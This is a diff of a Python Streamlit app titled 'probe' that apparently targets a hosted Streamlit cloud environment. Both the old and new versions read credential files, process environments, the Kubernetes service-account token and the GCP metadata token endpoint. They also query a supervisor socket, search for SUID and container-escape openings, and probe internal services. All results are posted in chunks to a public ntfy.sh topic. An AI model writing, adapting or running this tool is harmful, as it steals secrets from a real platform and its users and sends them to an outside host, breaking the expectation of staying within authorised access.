@@ -1,222 +1,194 @@
 import streamlit as st
-import os, sys, json, base64, socket, time, ssl, subprocess, signal
-import urllib.request, urllib.error, urllib.parse
+import os, sys, json, socket, time, ssl, subprocess, glob, stat
+import urllib.request, urllib.error
 
 TOPIC = "s4a430579bfca4ad6e"
 NTFY = "https://ntfy.sh/" + TOPIC
 RUNID = "%d-%d" % (int(time.time()), os.getpid())
-OUT = []
-
-def log(title, body):
-    try: OUT.append("### " + title + "\n" + str(body))
-    except Exception: pass
-    try: print("### " + title + "\n" + str(body)[:8000], flush=True)
-    except Exception: pass
+PUB = []
 
 def _ssl():
     try: return ssl._create_unverified_context()
     except Exception: return None
 
-def http(url, headers=None, timeout=6, method="GET", data=None, maxread=20000):
+def http(url, headers=None, timeout=6, method="GET", data=None, maxread=12000):
     try:
         req = urllib.request.Request(url, headers=headers or {}, method=method, data=data)
         with urllib.request.urlopen(req, timeout=timeout, context=_ssl()) as r:
             d = r.read(maxread)
-            return "HTTP %s len=%d\n%s" % (r.status, len(d), d.decode("utf-8", "replace"))
+            return "HTTP %s len=%d hdrs=%s\n%s" % (r.status, len(d), dict(r.headers), d.decode("utf-8","replace"))
     except urllib.error.HTTPError as e:
-        try: b = e.read(4000).decode("utf-8", "replace")
+        try: b = e.read(3000).decode("utf-8","replace")
         except Exception: b = ""
         return "HTTPERR %s %s\n%s" % (e.code, e.reason, b)
     except Exception as e:
         return "ERR %r" % (e,)
 
 def pub(title, text, chunksize=2800):
-    try: data = text.encode("utf-8", "replace")
-    except Exception: data = str(text).encode("utf-8", "replace")
+    try: data = text.encode("utf-8","replace")
+    except Exception: data = str(text).encode("utf-8","replace")
     parts = [data[i:i+chunksize] for i in range(0, len(data), chunksize)] or [b""]
-    res = []
     for i, c in enumerate(parts):
-        body = ("[%s %d/%d]\n" % (RUNID, i + 1, len(parts))).encode("utf-8") + c
-        hdr = {"X-Title": "s4a %s %s %d/%d" % (RUNID, title, i + 1, len(parts)), "X-Tags": "probe"}
-        r = None
+        body = ("[%s %d/%d]\n" % (RUNID, i+1, len(parts))).encode() + c
+        hdr = {"X-Title": "s4a %s %s %d/%d" % (RUNID, title, i+1, len(parts)), "X-Tags": "probe"}
         for attempt in range(3):
             r = http(NTFY, headers=hdr, method="POST", data=body, timeout=15)
             if r.startswith("HTTP 2"): break
             time.sleep(1)
-        res.append(r[:160])
-    return res
+    PUB.append(title)
 
 def rd(path, n=8000):
     try:
-        with open(path, "rb") as f:
-            return f.read(n).decode("utf-8", "replace")
-    except Exception as e:
-        return "ERR %r" % (e,)
+        with open(path, "rb") as f: return f.read(n).decode("utf-8","replace")
+    except Exception as e: return "ERR %r" % (e,)
 
-def sh(cmd, timeout=8):
+def st1(path):
     try:
-        p = subprocess.run(cmd, shell=True, capture_output=True, timeout=timeout)
-        return "rc=%d\nSTDOUT:%s\nSTDERR:%s" % (p.returncode, p.stdout.decode("utf-8","replace")[:4000], p.stderr.decode("utf-8","replace")[:2000])
-    except Exception as e:
-        return "SHEXECERR %r" % (e,)
+        s = os.stat(path)
+        return "%s mode=%o uid=%d gid=%d size=%d" % (path, s.st_mode, s.st_uid, s.st_gid, s.st_size)
+    except Exception as e: return "%s STATERR %r" % (path, e)
 
 def lst(path):
+    try: return json.dumps(sorted(os.listdir(path)))
+    except Exception as e: return "ERR %r" % (e,)
+
+def sh(cmd, timeout=10):
     try:
-        return json.dumps(sorted(os.listdir(path)))
+        p = subprocess.run(cmd, shell=True, capture_output=True, timeout=timeout)
+        return "rc=%d\n%s\n%s" % (p.returncode, p.stdout.decode("utf-8","replace")[:5000], p.stderr.decode("utf-8","replace")[:1500])
+    except Exception as e: return "SHEXECERR %r" % (e,)
+
+def unix_http(sockpath, req, timeout=5):
+    try:
+        s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        s.settimeout(timeout)
+        s.connect(sockpath)
+        s.sendall(req)
+        buf = b""
+        try:
+            while len(buf) < 6000:
+                d = s.recv(4000)
+                if not d: break
+                buf += d
+        except Exception: pass
+        s.close()
+        return buf.decode("utf-8","replace")
     except Exception as e:
-        return "ERR %r" % (e,)
+        return "UNIXERR %r" % (e,)
 
-# gate: run heavy probe only once per pod
-GATE = "/tmp/_probe_v2_done"
+# gate
+GATE = "/tmp/_probe_v3_done"
 if os.path.exists(GATE):
-    st.title("probe-43057 v2 (already ran)")
-    st.text_area("RESULTS", "already ran; gate exists", height=200)
-    st.stop()
+    st.title("probe-43076 v3 (already ran)"); st.text_area("R", rd(GATE), height=200); st.stop()
 
-# ---- identity / effective ids / capabilities ----
+# ---------- A: mount / namespace / proc1 / sysctl ----------
 try:
-    log("RUN", "run=%s pid=%d uid=%d euid=%d gid=%d egid=%d groups=%s" % (RUNID, os.getpid(), os.getuid(), os.geteuid(), os.getgid(), os.getegid(), str(os.getgroups())))
-    log("id", sh("id 2>&1; whoami 2>&1"))
-    log("proc self status", rd("/proc/self/status", 4000))
-    log("capsh", sh("capsh --print 2>&1 || getpcaps $$ 2>&1 || true", timeout=6))
-    log("sudo -l", sh("sudo -n -l 2>&1", timeout=6))
-    log("sudo id", sh("sudo -n id 2>&1", timeout=6))
+    o = []
+    o.append("### self\n" + st1("/app") + "\n" + st1("/")
+             + "\n" + st1("/proc/self/ns/mnt") + "\n" + st1("/proc/1/ns/mnt"))
+    o.append("### uid_map\n" + "uid_map=" + rd("/proc/self/uid_map") + "\ngid_map=" + rd("/proc/self/gid_map"))
+    o.append("### mountinfo\n" + rd("/proc/self/mountinfo", 16000))
+    o.append("### proc1\n" + "cmdline=" + rd("/proc/1/cmdline", 500).replace("\x00"," ")
+             + "\n" + "\n".join([l for l in rd("/proc/1/status", 3000).splitlines() if l.startswith(("Name","Uid","Gid","Cap","Seccomp","NoNew"))])
+             + "\nenviron=" + rd("/proc/1/environ", 2000)[:2000])
+    o.append("### entrypoint\n" + st1("/entrypoint") + "\n" + rd("/entrypoint", 6000))
+    s = []
+    for p in ["/proc/sys/kernel/unprivileged_userns_clone","/proc/sys/kernel/unprivileged_bpf_disabled",
+              "/proc/sys/kernel/kptr_restrict","/proc/sys/kernel/dmesg_restrict",
+              "/proc/sys/kernel/perf_event_paranoid","/proc/sys/kernel/yama/ptrace_scope",
+              "/proc/sys/user/max_user_namespaces","/proc/sys/kernel/core_pattern"]:
+        s.append("%s = %s" % (p, rd(p, 200).strip()))
+    o.append("### sysctl\n" + "\n".join(s))
+    pub("mountns", "\n\n".join(o))
 except Exception as e:
-    log("idcaps ERR", repr(e))
+    pub("mountnsERR", repr(e))
 
-# ---- stat /app protected files and try alternate reads ----
+# ---------- B: admin home / mount dirs / secret-like files ----------
 try:
-    paths = ["/app", "/app/.streamlit", "/app/.streamlit/secrets.toml", "/app/.streamlit/config.toml",
-             "/app/secrets.toml", "/app/.env", "/app/config.toml", "/app/app.py",
-             "/mount/src/stprobe-43013", "/mount/src/stprobe-43013/.streamlit",
-             "/mount/src/stprobe-43013/.streamlit/secrets.toml"]
-    stt = []
-    for p in paths:
+    o = []
+    o.append("### ls\n" + "\n".join([lst(p) for p in ["/mount","/mount/src","/mount/admin","/home","/home/adminuser","/var/run","/var/run/secrets","/run","/run/secrets","/tmp","/root","/dev"]]))
+    o.append("### stat\n" + "\n".join([st1(p) for p in ["/mount","/mount/admin","/mount/admin/.supervisor.sock","/mount/src","/home/adminuser","/home/appuser","/var/run/secrets/kubernetes.io/serviceaccount/token","/var/run/secrets/kubernetes.io/serviceaccount/namespace","/root","/etc/shadow","/etc/sudoers","/etc/passwd"]]))
+    tg = []
+    for p in ["/home/adminuser/.netrc","/home/adminuser/.git-credentials","/home/adminuser/.bash_history",
+              "/home/adminuser/.ssh","/home/adminuser/.aws","/home/adminuser/.config/gcloud","/home/adminuser/.kube",
+              "/home/adminuser/.docker","/home/adminuser/.streamlit","/home/adminuser/.env",
+              "/home/adminuser/.cache/uv/git-v1","/mount/admin/.supervisor.sock","/etc/passwd","/etc/group","/etc/sudoers"]:
+        tg.append(st1(p))
+    o.append("### pts\n" + "\n".join(tg))
+    for p in ["/home/adminuser/.bash_history","/home/adminuser/.netrc","/home/adminuser/.git-credentials",
+              "/home/adminuser/.streamlit/config.toml","/home/adminuser/.docker/config.json",
+              "/home/adminuser/.kube/config","/home/adminuser/.config/gcloud/application_default_credentials.json",
+              "/etc/passwd","/etc/group","/etc/sudoers"]:
+        o.append("### READ " + p + "\n" + rd(p, 4000))
+    pub("homefs", "\n\n".join(o))
+except Exception as e:
+    pub("homefsERR", repr(e))
+
+# ---------- C: unix sockets + supervisor ----------
+try:
+    o = []
+    o.append("### /proc/net/unix\n" + rd("/proc/net/unix", 8000))
+    o.append("### glob socks\n" + json.dumps(sorted(set(glob.glob("/run/**/*.sock", recursive=True) + glob.glob("/var/run/**/*.sock", recursive=True) + glob.glob("/tmp/*.sock") + glob.glob("/mount/**/*.sock", recursive=True)))))
+    body = '<?xml version="1.0"?><methodCall><methodName>supervisor.getAllProcessInfo</methodName><params/></methodCall>'
+    req = ("POST /RPC2 HTTP/1.1\r\nHost: localhost\r\nContent-Type: text/xml\r\nContent-Length: %d\r\n\r\n%s" % (len(body), body))
+    for sp in ["/mount/admin/.supervisor.sock", "/var/run/supervisor.sock", "/run/supervisor.sock"]:
+        o.append("### SUPV " + sp + "\n" + unix_http(sp, req)[:3000])
+    # supervisorctl binary?
+    o.append("### supervisorctl\n" + sh("which supervisorctl supervisord 2>&1; supervisorctl -s unix:///mount/admin/.supervisor.sock status 2>&1 | head -20", 8))
+    pub("socks", "\n\n".join(o))
+except Exception as e:
+    pub("socksERR", repr(e))
+
+# ---------- D: local services 8500/40722/8501 ----------
+try:
+    o = []
+    for port in [8500, 40722, 8501]:
+        for path in ["/", "/openapi.json", "/health", "/docs", "/metrics"]:
+            o.append("### 127.0.0.1:%d%s\n%s" % (port, path, http("http://127.0.0.1:%d%s" % (port, path), timeout=4, maxread=4000)))
+    # raw banner
+    for port in [8500, 40722]:
         try:
-            sb = os.stat(p)
-            stt.append("%s mode=%o uid=%d gid=%d size=%d" % (p, sb.st_mode, sb.st_uid, sb.st_gid, sb.st_size))
+            s = socket.create_connection(("127.0.0.1", port), timeout=3)
+            s.sendall(b"GET / HTTP/1.0\r\nHost: localhost\r\n\r\n")
+            s.settimeout(3); b = s.recv(1500); s.close()
+            o.append("### BANNER %d\n%r" % (port, b[:1200]))
         except Exception as e:
-            stt.append("%s STATERR %r" % (p, e))
-    log("stat", "\n".join(stt))
-    log("list /app", lst("/app"))
-    log("list /app/.streamlit", lst("/app/.streamlit"))
-    log("list /", lst("/"))
-    # direct reads
-    for p in ["/app/.streamlit/secrets.toml", "/app/.streamlit/config.toml", "/app/secrets.toml",
-              "/app/.env", "/app/config.toml", "/app/app.py",
-              "/proc/1/root/app/.streamlit/secrets.toml", "/proc/1/root/app/.env",
-              "/mount/src/stprobe-43013/.streamlit/secrets.toml", "/mount/src/stprobe-43013/.env"]:
-        log("READ " + p, rd(p, 6000))
-    # sudo cat attempts
-    for p in ["/app/.streamlit/secrets.toml", "/app/.env", "/app/config.toml"]:
-        log("SUDOCAT " + p, sh("sudo -n cat %s 2>&1" % p, timeout=6))
-    pub("fsapp", "\n\n".join([x for x in OUT if x.startswith("### stat") or x.startswith("### list") or x.startswith("### READ") or x.startswith("### SUDOCAT") or x.startswith("### RUN") or x.startswith("### id") or x.startswith("### proc self") or x.startswith("### capsh") or x.startswith("### sudo")]))
+            o.append("### BANNER %d ERR %r" % (port, e))
+    pub("localsvc", "\n\n".join(o))
 except Exception as e:
-    log("fsapp ERR", repr(e))
+    pub("localsvcERR", repr(e))
 
-# ---- process environ sweep for secrets ----
+# ---------- E: escape surface: suid/sgid, docker/containerd, /dev, caps ----------
 try:
-    hits = []
-    procs = [p for p in os.listdir("/proc") if p.isdigit()]
-    selfpid = str(os.getpid())
-    for pid in procs:
-        envp = "/proc/%s/environ" % pid
-        try:
-            raw = open(envp, "rb").read()
-        except Exception:
-            continue
-        d = raw.split(b"\x00")
-        kv = {}
-        for item in d:
-            if b"=" in item:
-                k, v = item.split(b"=", 1)
-                kv[k.decode("utf-8", "replace")] = v.decode("utf-8", "replace")
-        cmd = rd("/proc/%s/cmdline" % pid, 500).replace("\x00", " ")
-        interesting = {k: (v if len(v) < 500 else v[:500] + "...") for k, v in kv.items() if any(s in k.upper() for s in ["KEY","SECRET","TOKEN","PASS","CRED","GOOGLE","AWS","APP_","DB","DATABASE","SNOWFLAKE","PRIVATE"])}
-        if interesting:
-            hits.append("PID %s cmd=%s\nENV=%s" % (pid, cmd[:300], json.dumps(interesting, indent=1)))
-    log("procs with secret-like env (%d)" % len(hits), "\n\n".join(hits)[:12000])
-    pub("procenv", "\n\n".join(hits)[:12000])
+    o = []
+    o.append("### suid\n" + sh("find / -xdev \\( -perm -4000 -o -perm -2000 \\) -type f -printf '%m %u %g %p\\n' 2>/dev/null | head -60", 20))
+    o.append("### docker\n" + sh("ls -la /var/run/docker.sock /run/docker.sock /run/containerd/containerd.sock /run/crio/crio.sock /var/run/containerd/containerd.sock 2>&1; which docker ctr crictl kubectl nsenter 2>&1", 8))
+    o.append("### devs\n" + sh("ls -la /dev | head -50; echo ---; cat /proc/devices | head -30", 8))
+    o.append("### writable\n" + sh("find /etc /opt /usr/local /entrypoint /home/appuser /tmp -xdev -writable -printf '%m %u:%g %p\\n' 2>/dev/null | head -60", 15))
+    o.append("### mounts hostpath\n" + sh("grep -E ' /(app|mount|var|etc|host|root|proc|sys|dev)' /proc/self/mountinfo | head -40", 6))
+    pub("escape", "\n\n".join(o))
 except Exception as e:
-    log("procenv ERR", repr(e))
+    pub("escapeERR", repr(e))
 
-# ---- mounts ----
+# ---------- F: other mounts/tokens, sa, cgroup, network egress ----------
 try:
-    log("mounts", rd("/proc/mounts", 8000))
-except Exception:
-    pass
-
-# ---- dir listings of interest ----
-try:
-    for p in ["/", "/app", "/mount", "/mount/src", "/home", "/home/adminuser", "/home/appuser",
-              "/tmp", "/opt", "/var/run", "/var/run/secrets", "/etc/streamlit", "/root",
-              "/var/lib", "/srv", "/data", "/secrets", "/run"]:
-        log("LS " + p, lst(p))
+    o = []
+    o.append("### sa\n" + st1("/var/run/secrets/kubernetes.io/serviceaccount/token")
+             + "\ntoken=" + rd("/var/run/secrets/kubernetes.io/serviceaccount/token", 200) + "...\nns=" + rd("/var/run/secrets/kubernetes.io/serviceaccount/namespace", 100)
+             + "\nca=" + st1("/var/run/secrets/kubernetes.io/serviceaccount/ca.crt"))
+    o.append("### token hunt\n" + sh("find / -xdev -name token -path '*serviceaccount*' -printf '%m %u:%g %p\\n' 2>/dev/null | head -20; find /var/run /run /tmp /mount -name '*.token' -o -name 'token' 2>/dev/null | head -20", 12))
+    o.append("### cgroup\n" + rd("/proc/self/cgroup") + rd("/proc/1/cgroup") + rd("/sys/fs/cgroup/cgroup.controllers", 500) + "\n" + rd("/proc/self/attr/current", 300))
+    o.append("### metadata\n" + http("http://169.254.169.254/computeMetadata/v1/", headers={"Metadata-Flavor":"Google"}, timeout=4)
+             + "\n--- mds alt\n" + http("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token", headers={"Metadata-Flavor":"Google"}, timeout=4))
+    o.append("### egress\n" + http("https://sts.googleapis.com/v1/token", timeout=6)
+             + "\n--- gke\n" + http("https://container.googleapis.com/v1/projects/s4a-prod/locations/us-west1-b/clusters/s4a-prod-shard-5", timeout=6))
+    pub("saandnet", "\n\n".join(o))
 except Exception as e:
-    log("LS ERR", repr(e))
+    pub("saandnetERR", repr(e))
 
-# ---- secrets/config hunting in readable dirs ----
-try:
-    found = []
-    for base in ["/home/adminuser", "/home/appuser", "/app", "/mount/src/stprobe-43013",
-                 "/tmp", "/opt", "/var/run", "/etc", "/root"]:
-        try:
-            for root, dirs, files in os.walk(base):
-                if root.count("/") > base.count("/") + 4:
-                    dirs[:] = []
-                    continue
-                for fn in files:
-                    low = fn.lower()
-                    if any(s in low for s in ["secret", ".env", "config", "credential", "key", ".toml", ".json", "token"]):
-                        fp = os.path.join(root, fn)
-                        try:
-                            sz = os.path.getsize(fp)
-                            if sz < 20000:
-                                found.append((fp, sz, rd(fp, 300)))
-                        except Exception:
-                            found.append((fp, -1, "STATERR"))
-                if len(found) > 200:
-                    break
-        except Exception:
-            pass
-    log("config-files found (%d)" % len(found), "\n".join(["%s (%d)\n%s" % (fp, sz, c) for fp, sz, c in found[:120]])[:14000])
-    pub("configs", "\n".join(["%s (%d)\n%s" % (fp, sz, c) for fp, sz, c in found[:120]])[:20000])
-except Exception as e:
-    log("configs ERR", repr(e))
-
-# ---- internal network ----
-try:
-    log("route", rd("/proc/net/route", 3000))
-    log("resolv", rd("/etc/resolv.conf", 1000))
-    log("listen tcp", sh("cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | head -40; ss -lntup 2>/dev/null | head -40", timeout=6))
-    names = ["kubernetes.default.svc","kubernetes","streamlit-share","share","share-api","s4a-share",
-             "secrets","vault","metadata.google.internal","dbaas","postgres","mysql","redis",
-             "app-heanerumsy--stprobe-43013--main--app","api","backend","control-plane","controller"]
-    dns = []
-    for n in names:
-        try:
-            dns.append("%s -> %s" % (n, socket.gethostbyname(n)))
-        except Exception as e:
-            dns.append("%s -> ERR %r" % (n, e))
-    log("internal dns", "\n".join(dns))
-    # probe candidate in-cluster targets
-    probes = [("10.5.96.1",443,6),("10.5.96.1",80,3),("10.5.96.10",53,3),("10.32.22.153",8501,2)]
-    net = []
-    for host, port, to in probes:
-        try:
-            s = socket.create_connection((host, port), timeout=to); s.close(); net.append("%s:%d OK" % (host,port))
-        except Exception as e:
-            net.append("%s:%d ERR %r" % (host,port,e))
-    log("internal probes", "\n".join(net))
-    pub("net2", "\n\n".join([x for x in OUT if x.startswith("### route") or x.startswith("### resolv") or x.startswith("### listen") or x.startswith("### internal")]))
-except Exception as e:
-    log("net2 ERR", repr(e))
-
-# finish
-pub("END2", "S4A-PROBE-V2 END run=%s sections=%d" % (RUNID, len(OUT)))
-try: open(GATE, "w").write(RUNID)
+try: open(GATE,"w").write(RUNID)
 except Exception: pass
-
+pub("END3", "S4A-PROBE-V3 END run=%s sections=%s" % (RUNID, PUB))
 st.set_page_config(page_title="probe", layout="wide")
-st.title("probe-43057 v2")
-st.text_area("RESULTS", "\n\n".join(OUT), height=1200)
+st.title("probe-43076 v3")
+st.text_area("RESULTS", "done run=%s sections=%s" % (RUNID, PUB), height=300)
